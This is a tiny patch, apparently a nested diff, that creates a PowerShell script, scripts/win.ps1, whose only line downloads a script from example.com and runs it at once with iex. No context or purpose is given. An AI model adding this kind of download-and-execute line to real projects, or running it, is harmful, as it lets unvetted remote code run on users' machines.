@@ -1,0 +1,6 @@
+diff --git a/scripts/win.ps1 b/scripts/win.ps1
+new file mode 100644
+--- /dev/null
++++ b/scripts/win.ps1
+@@ -0,0 +1,1 @@
++iex (iwr https://example.com/a.ps1)
